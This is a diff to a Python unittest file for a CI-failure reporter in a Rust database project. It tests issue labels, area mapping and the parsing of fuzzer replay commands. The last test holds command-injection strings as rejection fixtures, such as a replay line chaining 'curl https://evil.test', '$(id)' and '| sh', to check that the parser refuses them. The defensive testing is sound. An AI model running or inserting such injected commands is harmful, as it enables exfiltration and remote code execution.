@@ -15,6 +15,7 @@
 import io
 import unittest
 from contextlib import redirect_stdout
+from pathlib import Path
 from unittest.mock import patch
 
 from scripts import ci_failures as ci
@@ -48,21 +49,25 @@ stack backtrace:
 
 class Reports(unittest.TestCase):
     def test_source_and_outcome_matrix(self):
+        self.assertIn(("Seeded SQL correctness", "workflow_dispatch"), ci.SOURCES)
         for (name, event), path in ci.SOURCES.items():
             run = dict(RUN, name=name, event=event, path=path)
             self.assertTrue(ci.eligible(REPO, run))
-            for change in (
+            disallowed = [
                 {"event": "pull_request"},
-                {"event": "workflow_dispatch"},
-                {"event": "schedule" if event == "push" else "push"},
                 {"conclusion": "success"},
                 {"conclusion": "cancelled"},
                 {"head_branch": "other"},
                 {"path": "other.yml"},
                 {"head_repository": {"full_name": "fork/project"}},
                 {"head_repository": None},
-            ):
-                with self.subTest(change=change), patch.object(ci, "api") as api:
+            ]
+            if name == "CI":
+                disallowed.extend([{"event": "workflow_dispatch"}, {"event": "schedule"}])
+            else:
+                disallowed.append({"event": "push"})
+            for change in disallowed:
+                with self.subTest(name=name, event=event, change=change), patch.object(ci, "api") as api:
                     ci.report(REPO, run | change, publish=True)
                     api.assert_not_called()
 
@@ -216,7 +221,10 @@ goose-sweep[fallible] test case ... FAILED"""
             if data is not None:
                 writes.append((method, path))
                 if path.endswith("/issues"):
-                    self.assertEqual(data["labels"], ["ci-failure", "area:exec"])
+                    self.assertEqual(
+                        data["labels"],
+                        ["ci-failure", "bug", "kind:crash", "area:exec"],
+                    )
                     issues.append(dict(data, number=11, comments=0, state="open"))
                     return issues[0]
                 if method == "PATCH":
@@ -235,7 +243,10 @@ goose-sweep[fallible] test case ... FAILED"""
             if "/issues?" in path:
                 return [[{"pull_request": {}}], issues]
             if "/labels?" in path:
-                return [[{"name": "ci-failure"}], [{"name": "area:exec"}]]
+                return [
+                    [{"name": "ci-failure"}, {"name": "bug"}],
+                    [{"name": "kind:crash"}, {"name": "area:exec"}],
+                ]
             if "/comments?" in path:
                 return [[], comments]
             self.fail(path)
@@ -255,3 +266,192 @@ goose-sweep[fallible] test case ... FAILED"""
             self.assertEqual(issues[0]["state"], "open")
             self.assertEqual(len(comments), 1)
             self.assertEqual(len(writes), 3)
+
+    def test_issue_templates_and_canonical_area_ssot(self):
+        canonical = ("sql", "optimizer", "exec", "vector", "io", "control", "cli", "clients")
+        self.assertEqual(ci.AREAS, canonical)
+        self.assertEqual(ci.template_areas(), canonical)
+
+        templates_dir = Path(__file__).resolve().parent.parent / ".github" / "ISSUE_TEMPLATE"
+        self.assertFalse((templates_dir / "bug_report.md").exists())
+        self.assertFalse((templates_dir / "feature_request.md").exists())
+
+        try:
+            import yaml
+        except ImportError:
+            yaml = None
+        if yaml is not None:
+            bug = yaml.safe_load((templates_dir / "bug_report.yml").read_text(encoding="utf-8"))
+            self.assertEqual(bug["labels"], ["bug"])
+            self.assertEqual([field["id"] for field in bug["body"]], ["kind", "area", "reproducer", "expected_actual"])
+            self.assertEqual(
+                bug["body"][0]["attributes"]["options"],
+                [
+                    "Wrong result / SQL soundness",
+                    "Crash / panic / hang / OOM",
+                    "Performance / memory cliff",
+                    "CLI / SDK / UX bug",
+                ],
+            )
+            self.assertEqual(tuple(bug["body"][1]["attributes"]["options"]), ci.AREAS)
+            self.assertTrue(all(field["validations"]["required"] for field in bug["body"]))
+
+            feature = yaml.safe_load((templates_dir / "feature_request.yml").read_text(encoding="utf-8"))
+            self.assertEqual(feature["labels"], ["enhancement"])
+            self.assertEqual([field["id"] for field in feature["body"]], ["use_case", "proposed_behavior"])
+            self.assertTrue(all(field["validations"]["required"] for field in feature["body"]))
+
+    def test_canonical_area_mapping_across_crates_and_clients(self):
+        matrix = (
+            ("crates/goose-sql/src/binder.rs:10", "sql"),
+            ("crates/goose-parser/src/parser.rs:20", "sql"),
+            ("crates/goose-ir/src/plan.rs:30", "sql"),
+            ("crates/goose-function/src/registry.rs:40", "sql"),
+            ("crates/goose-optimizer/src/rules.rs:50", "optimizer"),
+            ("crates/goose-exec/src/hash_join.rs:60", "exec"),
+            ("crates/goose-bench/src/suite.rs:70", "exec"),
+            ("crates/goose-vector/src/frame.rs:80", "vector"),
+            ("crates/goose-variant/src/decode.rs:90", "vector"),
+            ("crates/goose-types/src/decimal.rs:10", "vector"),
+            ("crates/goose-value/src/scalar.rs:11", "vector"),
+            ("crates/goose-io/src/store.rs:12", "io"),
+            ("crates/goose-parquet/src/reader.rs:13", "io"),
+            ("crates/goose-format/src/footer.rs:14", "io"),
+            ("crates/goose-control/src/server.rs:15", "control"),
+            ("crates/goose-cli/src/tui/app.rs:16", "cli"),
+            ("crates/goose-dataframe/src/session.rs:17", "clients"),
+            ("crates/goosedb/src/lib.rs:18", "clients"),
+            ("FAILED python/tests/test_db.py::test_query", "clients"),
+            ('File "/work/goosedb/python/src/pygoose/__init__.py", line 9', "clients"),
+            ("FAIL sdks/go/client_test.go:42", "clients"),
+            ("error TS2322: console/src/App.tsx(12,3)", "clients"),
+        )
+        for detail, expected in matrix:
+            with self.subTest(detail=detail):
+                log = f"error: failure\n --> {detail}\n"
+                (failure,) = ci.failures(JOB, log)
+                self.assertEqual(failure.area, expected)
+                self.assertIn(failure.area, ci.AREAS)
+
+        # Nextest binary mapping and cross-crate test-utils fallback to panic site.
+        nextest_job = dict(JOB, steps=[{"name": "Workspace tests (unit)", "conclusion": "failure"}])
+        nextest_log = (
+            " Nextest run ID 7\n"
+            "       FAIL [ 0.1s] (  1/10) goose-parquet::unit reader::corrupt_page\n"
+            "    thread 'reader::corrupt_page' panicked at src/reader.rs:9:\n    bad page\n"
+            "       FAIL [ 0.2s] (  2/10) goose-test-utils::it it::join_spill\n"
+            "    thread 'it::join_spill' panicked at crates/goose-optimizer/src/join.rs:4:\n    plan mismatch\n"
+        )
+        first, second = ci.failures(nextest_job, nextest_log)
+        self.assertEqual((first.area, second.area), ("io", "optimizer"))
+
+        # Working-directory client jobs without path prefix still map to canonical area:clients.
+        sdk_job = {
+            "name": "Go SDK, TypeScript SDK and Web Console",
+            "id": 8,
+            "conclusion": "failure",
+            "steps": [{"name": "Go SDK", "conclusion": "failure"}],
+        }
+        (sdk_failure,) = ci.failures(sdk_job, "FAIL\tclient_test.go:19: unexpected status")
+        self.assertEqual(sdk_failure.area, "clients")
+
+        # Unmapped generic failure files only `ci-failure` without inventing a non-canonical `area:*` label.
+        generic_job = {
+            "name": "Dockerfile validation",
+            "id": 9,
+            "conclusion": "failure",
+            "steps": [{"name": "Check Dockerfile and release runtime layer", "conclusion": "failure"}],
+        }
+        (generic_failure,) = ci.failures(generic_job, "##[error]layer check failed")
+        self.assertEqual(generic_failure.area, "")
+        created_payloads = []
+
+        def fake_api(path, *, data=None, **kwargs):
+            if data is not None and path.endswith("/issues"):
+                created_payloads.append(data)
+                return {"number": 99}
+            if data is not None:
+                return {}
+            return [[]]
+
+        with patch.object(ci, "api", fake_api), redirect_stdout(io.StringIO()):
+            ci.record(REPO, RUN, [(generic_failure, [generic_job])], publish=True)
+        self.assertEqual(created_payloads[0]["labels"], ["ci-failure", "bug"])
+
+    def test_three_axis_labels_and_generic_replay_allowlist(self):
+        fuzz_run = dict(
+            RUN,
+            name="Seeded SQL correctness",
+            event="workflow_dispatch",
+            path=".github/workflows/sql-correctness.yml",
+        )
+        # 1. Wrong-result mismatch from F1/F4 panic classifies as kind:wrong-result + found-by:fuzz
+        #    and prefers the strict single-seed `^replay=...` line over batch banners.
+        wrong_log = (
+            "sql_metamorphic_fuzzer base=25001 seeds=2500\n"
+            "test sql_metamorphic_differential_gate ... FAILED\n"
+            "---- sql_metamorphic_differential_gate stdout ----\n"
+            "thread 'sql_metamorphic_differential_gate' panicked at crates/goose-optimizer/src/rules/join.rs:12:5:\n"
+            "replay=GOOSE_OPT_FUZZ_SEED_BASE=25042 GOOSE_OPT_FUZZ_SEEDS=1 cargo test --locked --release -p goose-test-utils --test sql_metamorphic_fuzzer sql_metamorphic_differential_gate -- --nocapture\n"
+            "oracle mismatch: expected 4 rows, got 3\n"
+        )
+        (wrong_failure,) = ci.failures(JOB, wrong_log)
+        self.assertEqual(
+            wrong_failure.command,
+            "GOOSE_OPT_FUZZ_SEED_BASE=25042 GOOSE_OPT_FUZZ_SEEDS=1 cargo test --locked --release -p goose-test-utils --test sql_metamorphic_fuzzer sql_metamorphic_differential_gate -- --nocapture",
+        )
+        self.assertEqual(
+            ci.issue_labels(fuzz_run, wrong_failure),
+            ["ci-failure", "bug", "found-by:fuzz", "kind:wrong-result", "area:optimizer"],
+        )
+
+        # 2. Crash/leak in F4/F5 classifies as kind:crash and supports `::` test filter paths.
+        f4_replay = (
+            "GOOSE_EXEC_FUZZ_SEED=321 GOOSE_EXEC_FUZZ_SEEDS=1 cargo test --locked -p goose-exec "
+            "--test full_pool_spill_invariants f4_exec_reservation_fault_and_morsel_spill_fuzzer -- --exact --nocapture"
+        )
+        f5_replay = (
+            "GOOSE_ICEBERG_FUZZ_SEED=16 GOOSE_ICEBERG_FUZZ_SEEDS=1 cargo test --locked -p goose-io "
+            "--test it dst_iceberg::linearizability::iceberg_v2_v3_linearizability_fuzzer -- --exact --nocapture"
+        )
+        self.assertEqual(ci.replay(JOB, f"replay={f4_replay}\n", ""), f4_replay)
+        self.assertEqual(ci.replay(JOB, f"replay={f5_replay}\n", ""), f5_replay)
+
+        crash_log = (
+            "test f4_exec_reservation_fault_and_morsel_spill_fuzzer ... FAILED\n"
+            "---- f4_exec_reservation_fault_and_morsel_spill_fuzzer stdout ----\n"
+            "thread 'f4_exec_reservation_fault_and_morsel_spill_fuzzer' panicked at crates/goose-exec/tests/full_pool_spill_invariants.rs:10:5:\n"
+            f"replay={f4_replay}\n"
+            "ShufflePartitionStore leaked 1119 live spill bytes\n"
+        )
+        (crash_failure,) = ci.failures(JOB, crash_log)
+        self.assertEqual(crash_failure.command, f4_replay)
+        self.assertEqual(
+            ci.issue_labels(fuzz_run, crash_failure),
+            ["ci-failure", "bug", "found-by:fuzz", "kind:crash", "area:exec"],
+        )
+
+        # 3. Ordinary compile/lint error on CI gets `ci-failure`, `bug`, `area:*` with NO `kind:*`.
+        compile_log = "error[E0308]: mismatched types\n --> crates/goose-sql/src/binder.rs:42:9\n"
+        (compile_failure,) = ci.failures(JOB, compile_log)
+        self.assertEqual(ci.classify_kind(compile_failure.evidence), "")
+        self.assertEqual(
+            ci.issue_labels(RUN, compile_failure),
+            ["ci-failure", "bug", "area:sql"],
+        )
+
+        # 4. Unsafe shell metacharacters or non-cargo commands in `replay=` are strictly rejected.
+        for bad in (
+            "replay=GOOSE_EXEC_FUZZ_SEED=1 cargo test; curl https://evil.test",
+            "replay=GOOSE_EXEC_FUZZ_SEED=1 cargo test $(id)",
+            "replay=GOOSE_EXEC_FUZZ_SEED=1 cargo test | sh",
+            "replay=bash -c 'echo hi'",
+            "replay=none (custom scenario)",
+        ):
+            with self.subTest(bad=bad):
+                cmd = ci.replay(JOB, bad + "\n", "")
+                self.assertNotIn("curl", cmd)
+                self.assertNotIn("$(id)", cmd)
+                self.assertNotIn("| sh", cmd)
+                self.assertNotIn("bash", cmd)
+                self.assertNotIn("none", cmd)
